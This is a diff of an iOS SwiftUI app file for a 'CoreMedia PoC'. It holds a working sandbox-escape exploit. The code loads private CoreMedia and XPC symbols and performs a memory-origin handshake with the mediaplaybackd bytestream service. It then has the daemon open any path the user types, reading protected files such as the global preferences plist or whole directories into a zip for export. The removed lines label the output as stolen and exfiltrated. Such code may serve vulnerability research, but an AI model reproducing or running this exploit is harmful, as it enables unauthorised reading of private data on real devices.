@@ -1,117 +1,293 @@
 //
-//  ContentView.swift — CoreMedia PoC (interactive GUI, matching the shipped IPA)
-//  GUI: Target path input + Run + Run Log + Clear + Export result.
-//  The exploit chain is parameterised: runChain(targetPath:onLog:).
+//  ContentView.swift
+//  MConfPoC
 //
+//  CoreMedia bytestream PoC.
+//  Runs only on explicit Run-button press. The target path is supplied in the UI.
+//  Results and short execution messages are saved inside Documents/.
+//
+
 import Foundation
 import SwiftUI
 import UIKit
 import Darwin
+import CoreFoundation
+
+// MARK: - Thread-Safe Logger
+
+private final class Logger {
+    private let logURL: URL
+    private let queue = DispatchQueue(label: "com.poc.logger.queue")
+
+    init() {
+        let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask).first!
+        self.logURL = docs.appendingPathComponent("run.log")
+    }
+
+    func resetLog() {
+        queue.async {
+            try? "".write(to: self.logURL, atomically: true, encoding: .utf8)
+        }
+    }
+
+    func log(_ message: String) {
+        queue.async {
+            let line = message + "\n"
+            if let data = line.data(using: .utf8) {
+                if let handle = try? FileHandle(forWritingTo: self.logURL) {
+                    handle.seekToEndOfFile()
+                    handle.write(data)
+                    try? handle.close()
+                } else {
+                    try? data.write(to: self.logURL, options: .atomic)
+                }
+            }
+        }
+    }
+}
+
+private let globalLogger = Logger()
+
+private final class ThreadSafeEHBox {
+    private var _desc = ""
+    private var _seen = false
+    private let lock = NSLock()
+
+    var desc: String {
+        get { lock.withLock { _desc } }
+        set { lock.withLock { _desc = newValue } }
+    }
+
+    var seen: Bool {
+        get { lock.withLock { _seen } }
+        set { lock.withLock { _seen = newValue } }
+    }
+}
+
+private func releaseFigReference(_ pointer: UnsafeMutableRawPointer?) {
+    guard let pointer else { return }
+    Unmanaged<CFTypeRef>.fromOpaque(pointer).release()
+}
+
+// MARK: - ContentView
 
 private let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask).first!
-private let t0 = Date()
+private let legacyTargetPath = "/private/var/mobile/Library/Preferences/.GlobalPreferences.plist"
 
-private final class EHBox {
-    var desc = ""
-    var seen = false
+private func outputFilename(for targetPath: String) -> String {
+    let name = URL(fileURLWithPath: targetPath).lastPathComponent
+    let safeName = name.isEmpty || name == "/" ? "target.bin" : name
+    return safeName
 }
 
-// MARK: - Interactive GUI
-struct ContentView: View {
-    @State private var targetPath = ""
-    @State private var status = "Ready"
-    @State private var isRunning = false
-    @State private var logText = ""
-    @State private var showExport = false
-    @State private var exportURL: URL? = nil
-    @State private var showSheet = false
-
-    var body: some View {
-        ScrollView {
-            VStack(alignment: .leading, spacing: 14) {
-                Text("CoreMedia PoC").font(.title3).fontWeight(.semibold)
-                Text(status).font(.footnote).foregroundColor(.secondary)
-                Text("Target path").font(.caption).foregroundColor(.secondary)
-                TextField("Enter target path", text: $targetPath)
-                    .textFieldStyle(.roundedBorder)
-                    .autocapitalization(.none).disableAutocorrection(true)
-                Button(action: runTapped) {
-                    Text(isRunning ? "Running..." : "Run").frame(maxWidth: .infinity)
-                }
-                .buttonStyle(.borderedProminent).disabled(isRunning)
-                HStack {
-                    Text("Run Log").font(.headline)
-                    Spacer()
-                    Button("Clear") { logText = ""; showExport = false }
-                        .font(.footnote).foregroundColor(.red)
-                }
-                Text(logText.isEmpty ? "Log output will appear here." : logText)
-                    .font(.system(.caption2, design: .monospaced))
-                    .frame(maxWidth: .infinity, minHeight: 280, alignment: .topLeading)
-                    .padding(10).background(Color(.secondarySystemBackground)).cornerRadius(10)
-                Button(action: exportTapped) {
-                    Text("Export result").frame(maxWidth: .infinity)
-                }
-                .buttonStyle(.bordered).disabled(!showExport)
-            }
-            .padding()
-        }
-        .sheet(isPresented: $showSheet) {
-            if let u = exportURL { ActivityView(activityItems: [u]) }
-        }
-    }
-
-    private func runTapped() {
-        guard !isRunning else { return }
-        let p = targetPath.trimmingCharacters(in: .whitespacesAndNewlines)
-        guard p.hasPrefix("/") else {
-            appendLog("Invalid target: enter an absolute file or directory path")
-            status = "Ready"; return
-        }
-        isRunning = true; status = "Running..."; showExport = false
-        let path = p
-        DispatchQueue.global(qos: .userInitiated).async {
-            runChain(targetPath: path) { line in
-                DispatchQueue.main.async { self.appendLog(line) }
-            }
-            DispatchQueue.main.async {
-                self.isRunning = false; self.status = "Done"; self.showExport = true
-                self.exportURL = writeExportFile()
-                self.showSheet = (self.exportURL != nil)
-            }
-        }
-    }
-    private func appendLog(_ s: String) {
-        let el = String(format: "%+.0fs", Date().timeIntervalSince(t0))
-        logText += "[\(el)] \(s)\n"
-    }
-    private func exportTapped() { showSheet = (exportURL != nil) }
-    private func writeExportFile() -> URL? {
-        let u = docs.appendingPathComponent("wave4_export_\(Int(Date().timeIntervalSince1970)).txt")
-        try? ("CoreMedia PoC — " + targetPath + "\n\n" + logText).write(to: u, atomically: true, encoding: .utf8)
-        return u
-    }
+private func recoveredFileURL(for targetPath: String) -> URL {
+    let filename = targetPath == legacyTargetPath
+        ? "GlobalPreferences.plist"
+        : outputFilename(for: targetPath)
+    return docs.appendingPathComponent(filename)
 }
 
-struct ActivityView: UIViewControllerRepresentable {
+private func recoveredZipURL(for targetPath: String) -> URL {
+    docs.appendingPathComponent(outputFilename(for: targetPath) + ".zip")
+}
+
+private struct ActivityView: UIViewControllerRepresentable {
     let activityItems: [Any]
+
     func makeUIViewController(context: Context) -> UIActivityViewController {
         UIActivityViewController(activityItems: activityItems, applicationActivities: nil)
     }
-    func updateUIViewController(_ ui: UIActivityViewController, context: Context) {}
+
+    func updateUIViewController(_ controller: UIActivityViewController, context: Context) {}
 }
 
-// MARK: - Parameterised exploit chain
-private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
-    func logLine(_ s: String) { onLog(s) }
-    logLine("=== CoreMedia bytestream PoC ===")
-    logLine("device=\(UIDevice.current.model) os=\(UIDevice.current.systemVersion) pid=\(getpid())")
-    logLine("Opening target path: \(targetPath)")
+struct ContentView: View {
+    @State private var status = "Ready"
+    @State private var isRunning = false
+    @State private var targetPath = ""
+    @State private var logs: [String] = []
+    @State private var showExport = false
+    @State private var resultURL: URL? = nil
+    @State private var didResetSessionLog = false
 
-// Step 1 — resolve symbols.
-    guard let cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_NOW | RTLD_LOCAL) else {
-        logLine("FAIL dlopen CoreMedia"); logLine("=== END ==="); return
+    private let panelColor = Color(uiColor: .secondarySystemBackground)
+    private let panelShape = RoundedRectangle(cornerRadius: 20, style: .continuous)
+
+    var body: some View {
+        GeometryReader { geometry in
+            VStack(alignment: .leading, spacing: 14) {
+                VStack(alignment: .leading, spacing: 10) {
+                    Text("CoreMedia PoC")
+                        .font(.headline)
+                    Text(status)
+                        .font(.system(.footnote, design: .monospaced))
+                        .foregroundStyle(.secondary)
+                }
+
+                VStack(alignment: .leading, spacing: 6) {
+                    Text("Target path")
+                        .font(.footnote)
+                        .foregroundStyle(.secondary)
+                    TextField("Enter target path", text: $targetPath)
+                        .font(.system(.body, design: .monospaced))
+                        .textInputAutocapitalization(.never)
+                        .autocorrectionDisabled()
+                        .textFieldStyle(.plain)
+                        .padding(.horizontal, 14)
+                        .padding(.vertical, 16)
+                        .background(panelColor)
+                        .clipShape(panelShape)
+                        .overlay(panelShape.stroke(Color.white.opacity(0.07), lineWidth: 1))
+                }
+
+                Button {
+                    guard !isRunning else { return }
+                    isRunning = true
+                    status = "Running…"
+                    resultURL = nil
+                    if !logs.isEmpty {
+                        logs.append("──────── New run ────────")
+                    }
+                    let requestedPath = targetPath
+                    let trimmedPath = requestedPath.trimmingCharacters(in: .whitespacesAndNewlines)
+                    let expectedResultURL = recoveredFileURL(for: trimmedPath)
+                    let expectedZipURL = recoveredZipURL(for: trimmedPath)
+                    
+                    DispatchQueue.global(qos: .userInitiated).async {
+                        runChain(targetPath: requestedPath) { line in
+                            DispatchQueue.main.async {
+                                logs.append(line)
+                                if line.hasPrefix("Saved "),
+                                   FileManager.default.fileExists(atPath: expectedZipURL.path) {
+                                    resultURL = expectedZipURL
+                                } else if line.hasPrefix("Saved "),
+                                          FileManager.default.fileExists(atPath: expectedResultURL.path) {
+                                    resultURL = expectedResultURL
+                                }
+                            }
+                        }
+                        DispatchQueue.main.async {
+                            isRunning = false
+                            status = "Finished — see Documents/run.log"
+                        }
+                    }
+                } label: {
+                    ZStack {
+                        Text("Run")
+                            .font(.system(size: 18, weight: .medium))
+                            .foregroundStyle(.white)
+                    }
+                    .frame(maxWidth: .infinity)
+                    .frame(height: 58)
+                    .contentShape(panelShape)
+                }
+                .buttonStyle(.plain)
+                .background(Color(uiColor: .systemBlue), in: panelShape)
+                .overlay(panelShape.stroke(Color.white.opacity(0.07), lineWidth: 1))
+                .disabled(isRunning)
+
+                HStack {
+                    Text("Run Log")
+                        .font(.headline)
+                        .foregroundStyle(.secondary)
+                    Spacer()
+                    Button("Clear", role: .destructive) {
+                        logs.removeAll()
+                        globalLogger.resetLog()
+                    }
+                    .disabled(isRunning)
+                }
+
+                ScrollViewReader { proxy in
+                    ScrollView {
+                        VStack(alignment: .leading, spacing: 5) {
+                            ForEach(Array(logs.enumerated()), id: \.offset) { index, line in
+                                Text(line)
+                                    .font(.system(.caption, design: .monospaced))
+                                    .frame(maxWidth: .infinity, alignment: .leading)
+                                    .id(index)
+                            }
+                        }
+                        .frame(maxWidth: .infinity, alignment: .leading)
+                        .padding(12)
+                    }
+                    .onChange(of: logs.count) { _ in
+                        if let lastIndex = logs.indices.last {
+                            proxy.scrollTo(lastIndex, anchor: .bottom)
+                        }
+                    }
+                }
+                .frame(maxWidth: .infinity, maxHeight: .infinity)
+                .background(panelColor)
+                .clipShape(panelShape)
+                .overlay(panelShape.stroke(Color.white.opacity(0.07), lineWidth: 1))
+
+                Button {
+                    guard resultURL != nil else { return }
+                    showExport = true
+                } label: {
+                    Label("Export result", systemImage: "square.and.arrow.up")
+                        .font(.body.weight(.medium))
+                        .foregroundStyle(.primary)
+                        .frame(maxWidth: .infinity)
+                        .frame(height: 50)
+                        .contentShape(RoundedRectangle(cornerRadius: 16, style: .continuous))
+                }
+                .buttonStyle(.plain)
+                .background(panelColor, in: RoundedRectangle(cornerRadius: 16, style: .continuous))
+                .overlay(RoundedRectangle(cornerRadius: 16, style: .continuous).stroke(Color.white.opacity(0.07), lineWidth: 1))
+                .disabled(resultURL == nil || isRunning)
+                .opacity(resultURL == nil || isRunning ? 0.45 : 1)
+            }
+            .padding(.horizontal)
+            .padding(.top, 84)
+            .padding(.bottom, 8)
+            .frame(width: geometry.size.width, height: geometry.size.height, alignment: .top)
+        }
+        .background(Color.black.ignoresSafeArea())
+        .preferredColorScheme(.dark)
+        .onAppear {
+            guard !didResetSessionLog else { return }
+            globalLogger.resetLog()
+            didResetSessionLog = true
+        }
+        .sheet(isPresented: $showExport) {
+            if let resultURL = resultURL {
+                ActivityView(activityItems: [resultURL])
+            }
+        }
     }
+}
+
+// MARK: - The chain
+
+private func runChain(targetPath requestedPath: String, onLog: @escaping (String) -> Void) {
+    func logLine(_ message: String) {
+        globalLogger.log(message)
+        onLog(message)
+    }
+    
+    logLine("Run started")
+    let dev = UIDevice.current
+    logLine("Device: \(dev.model), iOS \(dev.systemVersion)")
+
+    let targetPath = requestedPath.trimmingCharacters(in: .whitespacesAndNewlines)
+    guard !targetPath.isEmpty, targetPath.hasPrefix("/") else {
+        logLine("Invalid target: enter an absolute file or directory path")
+        logLine("Run finished")
+        return
+    }
+    let outputName = targetPath == legacyTargetPath
+        ? "GlobalPreferences.plist"
+        : outputFilename(for: targetPath)
+    logLine("Target: \(targetPath)")
+
+    // Step 1 — resolve symbols.
+    guard let cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_NOW | RTLD_LOCAL) else {
+        logLine("CoreMedia load failed"); return
+    }
+    defer { dlclose(cm) }
+
     let rtld = UnsafeMutableRawPointer(bitPattern: -2)
     guard let pBasic = dlsym(cm, "FigXPCCreateBasicMessage"),
           let pBegin = dlsym(cm, "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1"),
@@ -121,6 +297,7 @@ private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
           let pConnCreate = dlsym(rtld, "xpc_connection_create_mach_service"),
           let pSetEH = dlsym(rtld, "xpc_connection_set_event_handler"),
           let pResume = dlsym(rtld, "xpc_connection_resume"),
+          let pConnCancel = dlsym(rtld, "xpc_connection_cancel"),
           let pSendReply = dlsym(rtld, "xpc_connection_send_message_with_reply"),
           let pVal = dlsym(rtld, "xpc_dictionary_get_value"),
           let pU64 = dlsym(rtld, "xpc_dictionary_get_uint64"),
@@ -134,7 +311,7 @@ private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
           let pTypeName = dlsym(rtld, "xpc_type_get_name"),
           let pRetain = dlsym(rtld, "xpc_retain"),
           let pRel = dlsym(rtld, "xpc_release") else {
-        logLine("FAIL dlsym missing symbol"); logLine("=== END ==="); return
+        logLine("Required symbol missing"); return
     }
 
     typealias FBasic = @convention(c) (UInt32, UInt64, UnsafeMutablePointer<UnsafeMutableRawPointer?>?) -> Int32
@@ -145,6 +322,7 @@ private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
     typealias FConnCreate = @convention(c) (UnsafePointer<CChar>, UnsafeMutableRawPointer?, UInt64) -> UnsafeMutableRawPointer?
     typealias FSetEH = @convention(c) (UnsafeMutableRawPointer?, AnyObject) -> Void
     typealias FResume = @convention(c) (UnsafeMutableRawPointer?) -> Void
+    typealias FConnCancel = @convention(c) (UnsafeMutableRawPointer?) -> Void
     typealias FSendReply = @convention(c) (UnsafeMutableRawPointer?, UnsafeMutableRawPointer?, UnsafeMutableRawPointer?, AnyObject) -> Void
     typealias FVal = @convention(c) (OpaquePointer?, UnsafePointer<CChar>) -> OpaquePointer?
     typealias FU64 = @convention(c) (OpaquePointer?, UnsafePointer<CChar>) -> UInt64
@@ -167,6 +345,7 @@ private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
     let fConnCreate = unsafeBitCast(pConnCreate, to: FConnCreate.self)
     let fSetEH = unsafeBitCast(pSetEH, to: FSetEH.self)
     let fResume = unsafeBitCast(pResume, to: FResume.self)
+    let fConnCancel = unsafeBitCast(pConnCancel, to: FConnCancel.self)
     let fSendReply = unsafeBitCast(pSendReply, to: FSendReply.self)
     let fVal = unsafeBitCast(pVal, to: FVal.self)
     let fU64 = unsafeBitCast(pU64, to: FU64.self)
@@ -191,11 +370,24 @@ private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
         return String(cString: n)
     }
 
-    // Step 2 — connect (no entitlement required).
+    // Step 2 — connect.
     guard let conn = "com.apple.coremedia.mediaplaybackd.bytestream.xpc".withCString({ fConnCreate($0, nil, 0) }) else {
-        logLine("FAIL xpc_connection_create"); logLine("=== END ==="); return
+        logLine("XPC connection failed"); return
     }
-    let ehBox = EHBox()
+    
+    var memoryRecipient: UnsafeMutableRawPointer? = nil
+    var memoryOrigin: UnsafeMutableRawPointer? = nil
+
+    defer {
+        releaseFigReference(memoryOrigin)
+        releaseFigReference(memoryRecipient)
+        fConnCancel(conn)
+        fRel(OpaquePointer(conn))
+        logLine("XPC connection cancelled and released")
+        logLine("Run finished")
+    }
+
+    let ehBox = ThreadSafeEHBox()
     let eh: @convention(block) (UnsafeMutableRawPointer?) -> Void = { obj in
         guard let obj = obj else { return }
         ehBox.desc = "\(typeName(OpaquePointer(obj))): \(String(desc(OpaquePointer(obj)).prefix(200)))"
@@ -203,153 +395,217 @@ private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
     }
     fSetEH(conn, eh as AnyObject)
     fResume(conn)
-    logLine("STEP2 connected to mediaplaybackd.bytestream.xpc")
+    logLine("XPC connected")
 
     func send(_ m: UnsafeMutableRawPointer?) -> (OpaquePointer?, String) {
         guard let m = m else { return (nil, "nil") }
         let sem = DispatchSemaphore(value: 0)
         var out: OpaquePointer? = nil
         var tn = "?"
+        var isTimedOut = false
+        let lock = NSLock()
+
         let hb: @convention(block) (UnsafeMutableRawPointer?) -> Void = { obj in
-            guard let obj = obj else { sem.signal(); return }
-            tn = typeName(OpaquePointer(obj))
-            if tn == "dictionary" || tn == "error" {
-                fRetain(OpaquePointer(obj))
-                out = OpaquePointer(obj)
+            lock.withLock {
+                guard !isTimedOut else { return }
+                guard let obj = obj else { sem.signal(); return }
+                tn = typeName(OpaquePointer(obj))
+                if tn == "dictionary" || tn == "error" {
+                    fRetain(OpaquePointer(obj))
+                    out = OpaquePointer(obj)
+                }
+                sem.signal()
             }
-            sem.signal()
         }
         fSendReply(conn, m, nil, hb as AnyObject)
-        if sem.wait(timeout: .now() + 8) != .success { return (nil, "timeout-8s") }
+        if sem.wait(timeout: .now() + 8) != .success {
+            lock.withLock { isTimedOut = true }
+            return (nil, "timeout-8s")
+        }
         return (out, tn)
     }
 
     // Step 3 — memory-origin handshake.
+    var rp2Ready = false
+    var handshakeReady = false
+
     var rp1Msg: UnsafeMutableRawPointer? = nil
-    if fBasic(0x2e727031, 0, &rp1Msg) == 0, let m1 = rp1Msg {           // '.rp1'
+    if fBasic(0x2e727031, 0, &rp1Msg) == 0, let m1 = rp1Msg {
         let (r1, t1) = send(m1)
-        logLine("STEP3 '.rp1' reply=\(t1)")
+        let replyDetail = (t1 == "error") ? " — \(desc(r1))" : ""
+        logLine("Handshake 1: \(t1)\(replyDetail)")
         fRel(OpaquePointer(m1))
+
         if let r1 = r1, t1 == "dictionary" {
             var rp2Msg: UnsafeMutableRawPointer? = nil
-            if fBasic(0x2e727032, 0, &rp2Msg) == 0, let m2 = rp2Msg {   // '.rp2'
-                var recip: UnsafeMutableRawPointer? = nil
-                let cr = "mconf".withCString { fRecip(r1, m2, $0, &recip) }
-                let (r2, t2) = send(m2)
-                logLine("STEP3 '.rp2' recipSt=\(cr) reply=\(t2)")
-                if let r2 = r2 { fRel(r2) }
+            if fBasic(0x2e727032, 0, &rp2Msg) == 0, let m2 = rp2Msg {
+                let cr = "mconf".withCString { fRecip(r1, m2, $0, &memoryRecipient) }
+                logLine("Recipient creation: status=\(cr), object=\(memoryRecipient == nil ? "nil" : "present")")
+
+                if cr == 0, memoryRecipient != nil {
+                    let (r2, t2) = send(m2)
+                    let replyDetail2 = (t2 == "error") ? " — \(desc(r2))" : ""
+                    logLine("Handshake 2: \(t2)\(replyDetail2)")
+                    rp2Ready = (t2 == "dictionary" && r2 != nil)
+                    if let r2 = r2 { fRel(r2) }
+                } else {
+                    logLine("Handshake 2 skipped: memory recipient was not created")
+                }
                 fRel(OpaquePointer(m2))
+            } else {
+                logLine("Handshake 2 message creation failed")
             }
             fRel(r1)
         }
-    }
-    var orgMsg: UnsafeMutableRawPointer? = nil
-    if fBasic(0x2e6f7267, 0, &orgMsg) == 0, let om = orgMsg {           // '.org'
-        let bg = fBegin(om)
-        let (or, ot) = send(om)
-        logLine("STEP3 '.org' beginSt=\(bg) reply=\(ot)")
-        if let or = or {
-            if ot == "dictionary" {
-                var origin: UnsafeMutableRawPointer? = nil
-                let cp = fComp(or, &origin)
-                logLine("STEP3 '.org' completeSt=\(cp) origin=\(origin != nil)")
-            } else {
-                logLine("STEP3 '.org' non-dict: \(String(desc(or).prefix(300)))")
-            }
-            fRel(or)
-        }
-        fRel(OpaquePointer(om))
+    } else {
+        logLine("Handshake 1 message creation failed")
     }
 
-    // fd handling: read out the stolen bytes / enumerate directories.
-    func takeFd(_ tag: String, fd: Int32) {
-        var st = stat()
-        let fs = fstat(fd, &st)
-        if fs == 0 && (st.st_mode & 0o170000) == 0o040000 {             // directory
-            if let dp = fdopendir(fd) {
-                var names: [String] = []
-                while let de = readdir(dp) {
-                    let n = withUnsafePointer(to: de.pointee.d_name) { p in
-                        p.withMemoryRebound(to: CChar.self, capacity: 1024) { String(cString: $0) }
+    if rp2Ready {
+        var orgMsg: UnsafeMutableRawPointer? = nil
+        if fBasic(0x2e6f7267, 0, &orgMsg) == 0, let om = orgMsg {
+            let bg = fBegin(om)
+            logLine("Origin begin: status=\(bg)")
+            if bg == 0 {
+                let (or, ot) = send(om)
+                let originReplyDetail = (ot == "error") ? " — \(desc(or))" : ""
+                logLine("Origin: \(ot)\(originReplyDetail)")
+                if let or = or {
+                    if ot == "dictionary" {
+                        let cp = fComp(or, &memoryOrigin)
+                        handshakeReady = (cp == 0 && memoryOrigin != nil)
+                        logLine("Origin established: \(handshakeReady ? "yes" : "no (status=\(cp))")")
+                    } else {
+                        logLine("Origin response was not a dictionary")
                     }
-                    names.append(n)
-                    if names.count >= 120 { break }
+                    fRel(or)
                 }
-                closedir(dp)
-                logLine("DIR-LIST[\(tag)] entries=\(names.count) sorted=\(names.sorted().joined(separator: ","))")
+            } else {
+                logLine("Origin begin failed; .org request skipped")
             }
+            fRel(OpaquePointer(om))
+        } else {
+            logLine("Origin message creation failed")
+        }
+    } else {
+        logLine("Origin handshake skipped: .rp1/.rp2 did not complete")
+    }
+
+    func directoryEntryName(_ entry: UnsafeMutablePointer<dirent>) -> String {
+        let capacity = MemoryLayout.size(ofValue: entry.pointee.d_name)
+        return withUnsafePointer(to: &entry.pointee.d_name) { namePointer in
+            namePointer.withMemoryRebound(to: CChar.self, capacity: capacity) {
+                String(cString: $0)
+            }
+        }
+    }
+
+    /// Перечисляет папку и возвращает обычные файлы
+    func getFilesInDirectory(fd: Int32) -> [String] {
+        guard let directory = fdopendir(fd) else {
+            let savedErrno = errno
+            close(fd)
+            logLine("Directory stream creation failed: errno=\(savedErrno)")
+            return []
+        }
+        defer { closedir(directory) } // closedir сам закроет fd
+
+        let directoryFD = dirfd(directory)
+        var fileNames: [String] = []
+
+        while true {
+            errno = 0
+            guard let entry = readdir(directory) else { break }
+            let name = directoryEntryName(entry)
+            if name == "." || name == ".." { continue }
+
+            var isRegularFile = false
+            var itemStat = stat()
+            let statResult = name.withCString {
+                fstatat(directoryFD, $0, &itemStat, AT_SYMLINK_NOFOLLOW)
+            }
+            
+            if statResult == 0 {
+                if (itemStat.st_mode & mode_t(S_IFMT)) == mode_t(S_IFREG) {
+                    isRegularFile = true
+                }
+            } else {
+                let dType = entry.pointee.d_type
+                if dType == UInt8(DT_REG) {
+                    isRegularFile = true
+                } else if dType != UInt8(DT_DIR) && dType != 4 {
+                    isRegularFile = true
+                }
+            }
+
+            if isRegularFile {
+                fileNames.append(name)
+            }
+        }
+
+        fileNames.sort { $0.localizedStandardCompare($1) == .orderedAscending }
+        return fileNames
+    }
+
+    // Сохраняет одиночный файл
+    func saveFile(fd: Int32, outputName: String) {
+        defer { close(fd) }
+        var st = stat()
+        guard fstat(fd, &st) == 0 else {
+            logLine("fstat failed: errno=\(errno)")
             return
         }
-        var head = [UInt8](repeating: 0, count: 64)
-        let got = pread(fd, &head, 64, 0)
-        var hex = ""
-        if got > 0 { hex = head.prefix(Int(got)).map { String(format: "%02x", $0) }.joined() }
-        let size = (fs == 0) ? Int64(st.st_size) : Int64(-1)
-        logLine("STOLEN[\(tag)] fd=\(fd) size=\(size) uid=\(fs == 0 ? st.st_uid : 0) mode=\(fs == 0 ? String(st.st_mode, radix: 8) : "?") head64=\(hex)")
-        if size > 0 && size <= 8_000_000 {
-            var buf = [UInt8](repeating: 0, count: Int(size))
-            let full = pread(fd, &buf, buf.count, 0)
-            if full > 0 {
-                let out = docs.appendingPathComponent("wave4_stolen_\(tag).bin")
-                try? Data(buf.prefix(full)).write(to: out)
-                logLine("EXFIL[\(tag)] \(full)B -> Documents/wave4_stolen_\(tag).bin")
-            }
+
+        let size = Int64(st.st_size)
+        guard size > 0 else {
+            logLine("File \(outputName) is empty (\(size) bytes)")
+            return
         }
-        close(fd)
+        guard size <= Int64(Int.max) else {
+            logLine("File \(outputName) is too large: \(size) bytes")
+            return
+        }
+        var buffer = [UInt8](repeating: 0, count: Int(size))
+        let count = pread(fd, &buffer, buffer.count, 0)
+        guard count > 0 else {
+            logLine("Read failed for \(outputName): errno=\(errno)")
+            return
+        }
+        let output = docs.appendingPathComponent(outputName)
+        do {
+            try Data(buffer.prefix(count)).write(to: output, options: .atomic)
+            logLine("Saved \(count) bytes: \(outputName)")
+        } catch {
+            logLine("Save failed for \(outputName): \(error.localizedDescription)")
+        }
     }
 
-    // 'Curl' probe: let the daemon open `path` and hand back the fd.
-    func probe(_ tag: String, _ path: String) {
+    // Проба пути через 'Curl' daemon
+    func probe(_ path: String) -> Int32? {
         let cfURL = URL(fileURLWithPath: path) as CFURL
         var msg: UnsafeMutableRawPointer? = nil
-        guard fBasic(0x4375726c, 0, &msg) == 0, let m = msg else {       // 'Curl'
-            logLine("PROBE[\(tag)] basic-msg failed"); return
+        guard fBasic(0x4375726c, 0, &msg) == 0, let m = msg else {
+            logLine("Request message failed for: \(path)"); return nil
         }
         _ = fSetURL(m, "CreationURL", Unmanaged.passUnretained(cfURL).toOpaque())
         fSetU64(OpaquePointer(m), "FileOpenOptions", 0)
         let (rp, rt) = send(m)
         fRel(OpaquePointer(m))
         guard rt == "dictionary", let rp = rp else {
-            logLine("PROBE[\(tag)] type=\(rt)"); if let rp = rp { fRel(rp) }; return
+            logLine("Request failed for \(path): \(rt)")
+            if let rp = rp { fRel(rp) }
+            return nil
         }
         guard let details = fVal(rp, "ByteStreamDetails") else {
             let err = fI64(rp, ".ErrorReturn")
-            logLine("DENIED[\(tag)] err=\(err) desc=\(String(desc(rp).prefix(400)))")
-            fRel(rp); return
+            logLine("Access denied for \(path) (\(err))")
+            fRel(rp)
+            return nil
         }
         let oid = fU64(details, "ObjectID")
-        let len = fU64(details, "EntireLength")
-        logLine("STREAM[\(tag)] oid=\(oid) len=\(len) dpid=\(fU64(details, "ServerPID")) path=\(path)")
         let fd = fDupFd(details, "FileDescriptor")
-        if fd >= 0 { takeFd(tag, fd: fd) } else { logLine("STREAM[\(tag)] no fd in details") }
 
-        // 'read' opcode — returns data directly on iOS <= 26.5 (harmless error on 27.0).
-        var mR: UnsafeMutableRawPointer? = nil
-        if fBasic(0x72656164, oid, &mR) == 0, let mR = mR {
-            fSetI64(OpaquePointer(mR), "Offset", 0)
-            fSetI64(OpaquePointer(mR), "Length", 64)
-            let (rr, rtr) = send(mR)
-            if rtr == "dictionary", let rr = rr {
-                var dlen = 0
-                if let dp = fGetData(rr, "BasicDataPointer", &dlen), dlen > 0 {
-                    let bp = dp.assumingMemoryBound(to: UInt8.self)
-                    var hex = ""
-                    for i in 0..<min(dlen, 64) { hex += String(format: "%02x", bp[i]) }
-                    logLine("READ[\(tag)] n=\(fI64(rr, "NumBytesRead")) len=\(dlen) head64=\(hex)")
-                    try? Data(bytes: dp, count: min(dlen, 4096))
-                        .write(to: docs.appendingPathComponent("wave4_read_\(tag).bin"))
-                } else {
-                    logLine("READ[\(tag)] n=\(fI64(rr, "NumBytesRead")) no-data \(String(desc(rr).prefix(200)))")
-                }
-                fRel(rr)
-            } else {
-                if let rr = rr { logLine("READ[\(tag)] err \(String(desc(rr).prefix(200)))"); fRel(rr) }
-                else { logLine("READ[\(tag)] type=\(rtr)") }
-            }
-            fRel(OpaquePointer(mR))
-        }
-
-        // close the stream server-side
+        // Закрываем стрим на сервере
         var mD: UnsafeMutableRawPointer? = nil
         if fBasic(0x646f6f6d, oid, &mD) == 0, let mD = mD {
             let (rd, _) = send(mD)
@@ -357,26 +613,94 @@ private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
             fRel(OpaquePointer(mD))
         }
         fRel(rp)
+
+        return fd >= 0 ? fd : nil
     }
 
-
-    // Control — the app's own sandbox refuses these same paths (errno 1 EPERM),
-    // proving the daemon-opened fd is the actual access vector.
-    func directOpenControl(_ tag: String, _ path: String) {
-        errno = 0
-        let fd = open(path, O_RDONLY)
-        if fd >= 0 {
+    if handshakeReady {
+        logLine("Opening target path: \(targetPath)")
+        if let initialFd = probe(targetPath) {
             var st = stat()
-            _ = fstat(fd, &st)
-            logLine("CTRL[\(tag)] direct-open OK (unexpected) size=\(st.st_size)")
-            close(fd)
+            if fstat(initialFd, &st) == 0 {
+                let fileType = st.st_mode & mode_t(S_IFMT)
+                if fileType == mode_t(S_IFDIR) {
+                    logLine("Target is a directory.")
+                    let fileNames = getFilesInDirectory(fd: initialFd)
+                    // Обратите внимание: close(initialFd) убран, так как getFilesInDirectory сам закрывает fd при вызове closedir.
+
+                    let tempDir = FileManager.default.temporaryDirectory.appendingPathComponent(UUID().uuidString)
+                    do {
+                        try FileManager.default.createDirectory(at: tempDir, withIntermediateDirectories: true)
+                    } catch {
+                        logLine("Failed to create temp directory: \(error.localizedDescription)")
+                        return
+                    }
+
+                    var totalBytesRead: Int64 = 0
+                    let basePath = targetPath.hasSuffix("/") ? targetPath : targetPath + "/"
+
+                    for name in fileNames {
+                        let fullFilePath = basePath + name
+                        if let fileFd = probe(fullFilePath) {
+                            var stFile = stat()
+                            if fstat(fileFd, &stFile) == 0 {
+                                let size = Int64(stFile.st_size)
+                                if size > 0 && size <= Int64(Int.max) {
+                                    var buffer = [UInt8](repeating: 0, count: Int(size))
+                                    let count = pread(fileFd, &buffer, buffer.count, 0)
+                                    if count > 0 {
+                                        let fileURL = tempDir.appendingPathComponent(name)
+                                        do {
+                                            try Data(buffer.prefix(count)).write(to: fileURL, options: .atomic)
+                                            totalBytesRead += Int64(count)
+                                        } catch {}
+                                    }
+                                }
+                            }
+                            close(fileFd)
+                        }
+                    }
+
+                    let zipFilename = outputName + ".zip"
+                    let destinationZipURL = docs.appendingPathComponent(zipFilename)
+                    try? FileManager.default.removeItem(at: destinationZipURL)
+
+                    let coordinator = NSFileCoordinator()
+                    var coordinationError: NSError?
+                    var successZip = false
+
+                    coordinator.coordinate(readingItemAt: tempDir, options: [.forUploading], error: &coordinationError) { zipURL in
+                        do {
